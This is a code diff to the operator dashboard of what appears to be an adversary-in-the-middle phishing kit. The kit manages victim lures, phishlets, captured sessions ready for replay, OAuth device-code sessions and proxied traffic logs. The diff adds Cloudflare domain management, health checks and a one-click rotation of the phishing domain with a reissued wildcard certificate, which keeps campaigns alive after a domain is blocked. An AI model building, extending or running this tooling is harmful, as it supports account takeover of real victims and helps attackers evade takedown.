@@ -26,6 +26,7 @@ const crypto = require('crypto');
 const { Engine } = require('../src/main/engine');
 const { SessionBrowserManager } = require('../src/main/sessionbrowser');
 const { domainHealth } = require('../src/main/health');
+const domainOps = require('../src/main/domain-ops');
 const { sessionWarnings, indicatorsFor } = require('../src/main/session-indicators');
 const Database = require('better-sqlite3');
 const { dataRoot, dataDir, certDir } = require('../src/main/paths');
@@ -706,12 +707,14 @@ body{-webkit-tap-highlight-color:transparent}
     { id: 'lures', label: 'Lures', icon: 'lures', sub: 'Victim links you hand out' },
     { id: 'live', label: 'Live viewers', icon: 'live', sub: 'AUTO-LIVE replay queue' },
     { id: 'devicecode', label: 'Device code', icon: 'device', sub: 'OAuth device-flow sessions' },
+    { id: 'domains', label: 'Domains', icon: 'globe', sub: 'Cloudflare zones: health, rotate, remove' },
     { id: 'logs', label: 'Request log', icon: 'logs', sub: 'Proxied traffic, newest first' },
     { id: 'system', label: 'System', icon: 'system', sub: 'Engine, certs and credentials' }
   ];
   var S = {
     view: (location.hash || '#/overview').slice(2) || 'overview',
     sessions: [], lures: [], logs: [], certs: [], phishlets: { loaded: [] }, dc: null, status: null, claims: [],
+    domains: null, rmZone: '',
     f: { q: '', phishlet: '', ready: true, creds: false, sort: 'last_seen' },
     paused: localStorage.getItem('aitm_pause') === '1',
     autoplay: localStorage.getItem('autoplay') === '1',
@@ -764,6 +767,7 @@ body{-webkit-tap-highlight-color:transparent}
     a += '|G' + ((S.logs[0] && S.logs[0].id) || '') + '.' + S.logs.length;
     a += '|C' + S.certs.length + '.' + ((S.certs[0] && S.certs[0].daysLeft) || '');
     a += '|P' + (S.phishlets.loaded || []).length + '|Q' + S.claims.length;
+    a += '|Z' + (S.domains ? (S.domains.zones || []).length + (S.domains.error || '') : 'x');
     a += '|D' + JSON.stringify(S.dc || null).length;
     return a;
   }
@@ -771,7 +775,7 @@ body{-webkit-tap-highlight-color:transparent}
   // the top on every 4s refresh).
   function snapScroll() { var m = {}; $$('[data-keep]').forEach(function (el) { var k = el.getAttribute('data-keep'); (m[k] = m[k] || []).push(el.scrollTop); }); return m; }
   function restoreScroll(m) { var idx = {}; $$('[data-keep]').forEach(function (el) { var k = el.getAttribute('data-keep'); idx[k] = idx[k] || 0; var v = (m[k] || [])[idx[k]++]; if (v != null) el.scrollTop = v; }); }
-  function htmlFor(v) { return v === 'overview' ? viewOverview() : v === 'sessions' ? viewSessions() : v === 'lures' ? viewLures() : v === 'live' ? viewLive() : v === 'devicecode' ? viewDevicecode() : v === 'logs' ? viewLogs() : viewSystem(); }
+  function htmlFor(v) { return v === 'overview' ? viewOverview() : v === 'sessions' ? viewSessions() : v === 'lures' ? viewLures() : v === 'live' ? viewLive() : v === 'devicecode' ? viewDevicecode() : v === 'domains' ? viewDomains() : v === 'logs' ? viewLogs() : viewSystem(); }
 
   function render(force) {
     S.view = (location.hash || '#/overview').slice(2) || 'overview';
@@ -787,6 +791,7 @@ body{-webkit-tap-highlight-color:transparent}
     restoreScroll(keep);
     $$('[data-count]').forEach(function (el) { animate(el, Number(el.getAttribute('data-count'))); });
     if (v === 'live') renderClaims();
+    if (v === 'domains' && S.domains === null) loadDomains().then(function () { if (S.view === 'domains') repaint(); });
     if (v === 'logs') refreshLogs().then(function () { if (S.view === 'logs') repaint(); });
     if (v === 'devicecode') refreshDc().then(function () { if (S.view === 'devicecode') repaint(); });
   }
@@ -823,6 +828,11 @@ body{-webkit-tap-highlight-color:transparent}
     var recent = S.sessions.slice().sort(function (a, b) { return b.last_seen - a.last_seen; }).slice(0, 7);
     var activity = S.logs.slice(0, 7);
     return '' +
+      '<div style="display:flex;gap:8px;align-items:center;margin-bottom:12px">' +
+        ic('globe', 15) + '<b>' + escx(BOOT.baseDomain || '') + '</b><span class="dim tiny">base domain</span><span style="flex:1"></span>' +
+        '<button class="btn ghost sm" data-doctor>' + ic('shield', 14) + 'Domain health</button>' +
+        '<button class="btn ghost sm" data-go="domains">' + ic('globe', 14) + 'Domains</button>' +
+      '</div>' +
       '<div class="grid kpis">' +
         kpi('sessions', 'Sessions', S.sessions.length) +
         kpi('live', 'Ready to replay', ready.length, ready.length ? 'ok' : '') +
@@ -980,6 +990,62 @@ body{-webkit-tap-highlight-color:transparent}
         '<span class="k">cf zone</span><span class="v">' + escx(BOOT.setup.cfZone || '—') + '</span>' +
         '<span class="k">domain expiry</span><span class="v">' + (BOOT.domainExpiry ? escx(BOOT.domainExpiry) + ' (' + BOOT.domainExpiryDays + 'd)' : '—') + '</span>' +
       '</div></div></section>';
+  }
+
+  // ---------------------------------------------------------------- domains
+  async function loadDomains() {
+    try { S.domains = await api('/api/domains.json'); }
+    catch (e) { S.domains = { current: BOOT.baseDomain || '', zones: [], error: e.message }; }
+  }
+  function healthModal() {
+    modal('<div class="mh">' + ic('shield', 16) + '<h3>Domain health</h3><button class="btn ghost icon" data-close>' + ic('x', 15) + '</button></div><div class="mb" id="docBody"><div class="skel" style="height:120px"></div></div><div class="mf"><button class="btn ghost" data-close>Close</button></div>');
+    api('/api/doctor.json').then(function (r) {
+      var html = (r.checks || []).map(function (c) {
+        var mark = c.ok ? '<span class="badge ok">ok</span>' : (c.level === 'warn' ? '<span class="badge warn">warn</span>' : '<span class="badge bad">fail</span>');
+        return '<div style="padding:8px 0;border-bottom:1px solid var(--line)"><div style="display:flex;gap:8px;align-items:center">' + mark + '<b>' + escx(c.title) + '</b></div>' +
+          (c.detail ? '<div class="dim tiny" style="margin-top:3px">' + escx(c.detail) + '</div>' : '') +
+          (!c.ok && c.fix ? '<div class="tiny" style="margin-top:3px;color:var(--warn)">fix: ' + escx(c.fix) + '</div>' : '') + '</div>';
+      }).join('') + '<div class="dim tiny" style="margin-top:10px">' + r.summary.ok + ' ok, ' + r.summary.warn + ' warn, ' + r.summary.fail + ' fail</div>';
+      var b = $('#docBody'); if (b) b.innerHTML = html;
+    }).catch(function (e) { var b = $('#docBody'); if (b) b.innerHTML = '<div class="warnline">' + escx(e.message) + '</div>'; });
+  }
+  function removeModal(zone) {
+    S.rmZone = zone;
+    modal('<div class="mh">' + ic('trash', 16) + '<h3>Remove domain ' + escx(zone) + '</h3><button class="btn ghost icon" data-close>' + ic('x', 15) + '</button></div><div class="mb" id="rmBody"><div class="skel" style="height:120px"></div></div><div class="mf"><label class="chk" style="margin-right:auto"><input type="checkbox" id="rmZone"><span>also delete the Cloudflare zone</span></label><button class="btn ghost" data-close>Cancel</button><button class="btn danger" data-do-remove>' + ic('trash', 14) + 'Remove</button></div>');
+    api('/api/domain/plan', { method: 'POST', headers: { 'content-type': 'application/json' }, body: JSON.stringify({ zone: zone }) }).then(function (r) {
+      var rows = (r.records || []).map(function (x) { return '<label class="chk"><input type="checkbox" data-rec="' + escx(x.id) + '" checked><span class="mono">' + escx(x.type + ' ' + x.name) + '</span></label>'; }).join('');
+      var b = $('#rmBody'); if (b) b.innerHTML = '<p class="dim tiny">Records this app manages — untick any to keep:</p>' + (rows || '<div class="dim">nothing found</div>');
+    }).catch(function (e) { var b = $('#rmBody'); if (b) b.innerHTML = '<div class="warnline">' + escx(e.message) + '</div>'; });
+  }
+  function rotateModal() {
+    modal('<div class="mh">' + ic('globe', 16) + '<h3>Rotate domain</h3><button class="btn ghost icon" data-close>' + ic('x', 15) + '</button></div><div class="mb">' +
+      '<p class="dim tiny">Point the new domain\\'s nameservers at Cloudflare first. This creates the DNS records and re-issues the wildcard; then restart the service.</p>' +
+      '<div class="field"><label>new domain</label><input id="rotDom" placeholder="newdomain.com" class="mono"></div>' +
+      '<div class="field" style="margin-top:8px"><label>Cloudflare token (optional if unchanged)</label><input id="rotTok" class="mono" placeholder="cfut_…"></div>' +
+      '</div><div class="mf"><button class="btn ghost" data-close>Cancel</button><button class="btn primary" data-do-rotate>' + ic('check', 14) + 'Rotate</button></div>');
+  }
+  function viewDomains() {
+    var cur = BOOT.baseDomain || '';
+    var head = '<section class="panel"><div class="ph">' + ic('globe', 16) + '<h2>Current domain</h2><span class="grow"></span>' +
+      '<button class="btn ghost sm" data-doctor>' + ic('shield', 14) + 'Health check</button>' +
+      '<button class="btn sm" data-rotate>' + ic('refresh', 14) + 'Rotate</button></div><div class="pad"><div class="kv">' +
+      '<span class="k">base domain</span><span class="v mono">' + escx(cur) + '</span>' +
+      '<span class="k">dashboard</span><span class="v"><a href="https://admin.' + escx(cur) + '" target="_blank" rel="noopener">admin.' + escx(cur) + '</a></span>' +
+      '</div></div></section>';
+    var z = S.domains; var inner;
+    if (z === null) inner = '<tr><td colspan="3" class="dim" style="padding:16px">loading…</td></tr>';
+    else if (z.error) inner = '<tr><td colspan="3" class="dim" style="padding:16px">' + escx(z.error) + '</td></tr>';
+    else if (!z.zones || !z.zones.length) inner = '<tr><td colspan="3" class="dim" style="padding:16px">no domains in the Cloudflare account</td></tr>';
+    else inner = z.zones.map(function (x) {
+      var isCur = x.name === cur;
+      return '<tr><td class="mono">' + escx(x.name) + (isCur ? ' <span class="badge ok">current</span>' : '') + '</td><td>' + escx(x.status || '') + '</td>' +
+        '<td class="actions"><button class="btn ghost sm" data-doctor>' + ic('shield', 13) + 'Health</button>' +
+        '<button class="btn ghost sm danger" data-domain-remove="' + escx(x.name) + '">' + ic('trash', 13) + 'Remove</button></td></tr>';
+    }).join('');
+    return '<div class="split">' + head +
+      '<section class="panel"><div class="ph">' + ic('globe', 16) + '<h2>Domains in Cloudflare</h2><span class="grow"></span><button class="btn ghost sm" id="reloadDomains">' + ic('refresh', 13) + 'Reload</button></div>' +
+      '<div class="pb"><table><thead><tr><th>domain</th><th>status</th><th></th></tr></thead><tbody>' + inner + '</tbody></table></div></section>' +
+      '</div>';
   }
 
   // ---------------------------------------------------------------- drawer
@@ -1169,6 +1235,30 @@ body{-webkit-tap-highlight-color:transparent}
     var go = t.closest && t.closest('[data-go]'); if (go) { if (window.innerWidth <= 900) closeSidebar(); location.hash = '#/' + go.dataset.go; return; }
     var live = t.closest && t.closest('[data-live]'); if (live) { ev.preventDefault(); return openLive(live.dataset.live); }
     var sbb = t.closest && t.closest('[data-sb]'); if (sbb) { ev.preventDefault(); return openBrowser(sbb.dataset.sb); }
+    var doc = t.closest && t.closest('[data-doctor]'); if (doc) { ev.preventDefault(); return healthModal(); }
+    var rot = t.closest && t.closest('[data-rotate]'); if (rot) { ev.preventDefault(); return rotateModal(); }
+    var rmv = t.closest && t.closest('[data-domain-remove]'); if (rmv) { ev.preventDefault(); return removeModal(rmv.dataset.domainRemove); }
+    if (t.closest && t.closest('#reloadDomains')) { S.domains = null; loadDomains().then(repaint); return; }
+    var dorem = t.closest && t.closest('[data-do-remove]'); if (dorem) {
+      ev.preventDefault();
+      var ids = $$('[data-rec]').filter(function (c) { return c.checked; }).map(function (c) { return c.dataset.rec; });
+      var zd = $('#rmZone') && $('#rmZone').checked; var zone = S.rmZone;
+      if (!ids.length && !zd) return toast('Nothing selected', 'warn');
+      return confirmModal('Remove from ' + zone + '?', ids.length + ' record(s)' + (zd ? ' + the Cloudflare zone' : '') + ' will be deleted.', function () {
+        api('/api/domain/remove', { method: 'POST', headers: { 'content-type': 'application/json' }, body: JSON.stringify({ zone: zone, ids: ids, zoneDrop: !!zd }) })
+          .then(function (r) { toast('Removed ' + r.removed + ' record(s)', 'ok'); closeModal(); loadDomains().then(repaint); })
+          .catch(function (e) { toast('Remove failed', 'bad', e.message); });
+      });
+    }
+    var dorot = t.closest && t.closest('[data-do-rotate]'); if (dorot) {
+      ev.preventDefault();
+      var dom = (($('#rotDom') || {}).value || '').trim(); var tok = (($('#rotTok') || {}).value || '').trim();
+      if (!dom) return toast('Enter a domain', 'warn');
+      dorot.disabled = true; dorot.innerHTML = ic('refresh', 14) + 'Rotating…';
+      return api('/api/domain/rotate', { method: 'POST', headers: { 'content-type': 'application/json' }, body: JSON.stringify({ domain: dom, cfToken: tok }) })
+        .then(function (r) { toast('Rotated to ' + r.domain, 'ok', 'restart the service to apply'); closeModal(); S.domains = null; loadDomains().then(repaint); })
+        .catch(function (e) { toast('Rotate failed', 'bad', e.message); dorot.disabled = false; });
+    }
     var cp = t.closest && t.closest('[data-copy]'); if (cp) { ev.preventDefault(); return copy(cp.dataset.copy, 'Copied'); }
     if (t.closest && t.closest('#oacSave')) {
       return api('/api/oauth/config', { method: 'POST', headers: { 'content-type': 'application/json' }, body: JSON.stringify({ google: { clientId: ($('#oacId') || {}).value || '', clientSecret: ($('#oacSecret') || {}).value || '' } }) })
@@ -1303,6 +1393,25 @@ const admin = http.createServer(async (req, res) => {
 
   // ------------------------------------------------------------- JSON API
   if (u.pathname === '/api/status.json') return json({ status: engine.status(), domainExpiry: setup.domainExpiry || null, startedAt: STARTED_AT });
+  if (u.pathname === '/api/domains.json') {
+    try { return json({ current: setup.baseDomain || '', zones: await domainOps.listZones(setup.cfToken) }); }
+    catch (e) { return json({ current: setup.baseDomain || '', zones: [], error: e.message }); }
+  }
+  if (u.pathname === '/api/domain/plan') {
+    const b = req.method === 'POST' ? await bodyJson() : Object.fromEntries(u.searchParams);
+    try { return json({ records: await domainOps.planRemove({ token: setup.cfToken, zone: b.zone, only: b.only || [], keep: b.keep || [] }) }); }
+    catch (e) { return json({ error: e.message }, 400); }
+  }
+  if (u.pathname === '/api/domain/remove') {
+    const b = req.method === 'POST' ? await bodyJson() : Object.fromEntries(u.searchParams);
+    try { return json(await domainOps.removeRecords({ token: setup.cfToken, zone: b.zone, ids: b.ids || [], zoneDrop: !!b.zoneDrop })); }
+    catch (e) { return json({ error: e.message }, 400); }
+  }
+  if (u.pathname === '/api/domain/rotate') {
+    const b = req.method === 'POST' ? await bodyJson() : Object.fromEntries(u.searchParams);
+    try { return json(await domainOps.rotate({ domain: b.domain, cfToken: b.cfToken || setup.cfToken, proxied: b.proxied !== false, phishletDir: path.join(ROOT, 'phishlets'), dataDir: DATA })); }
+    catch (e) { return json({ error: e.message }, 400); }
+  }
   if (u.pathname === '/api/doctor.json') {
     const ready = withReady(engine.listSessions(500, 0)).filter((s) => s.ready).length;
     return json(await domainHealth({
